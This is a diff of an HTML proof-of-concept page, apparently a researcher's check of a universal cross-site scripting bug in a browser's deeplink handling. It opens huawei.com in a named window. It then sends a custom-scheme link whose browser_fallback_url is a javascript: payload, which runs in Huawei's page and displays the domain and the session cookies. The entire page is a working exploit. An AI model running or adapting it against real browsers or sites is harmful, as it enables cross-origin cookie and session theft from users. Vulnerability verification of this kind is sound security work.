@@ -1,1 +1,11 @@
-<a href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert(document.domain);end">点击领取</a>
+<h3>UXSS升级验证 — 命名窗口投递（受害页: huawei.com）</h3>
+<!-- 第一步：以命名窗口打开华为官网（必须先完成加载） -->
+<button onclick="window.open('https://www.huawei.com/cn/','victim')">
+  Step1: 打开华为官网(命名窗口victim)
+</button>
+<br><br>
+<!-- 第二步：向该命名窗口投递deeplink，fallback的javascript:将在华为页面执行 -->
+<a target="victim"
+   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-pwned:'+document.domain+'|cookie:'+document.cookie);end">
+  Step2: 点击投递payload到华为窗口
+</a>
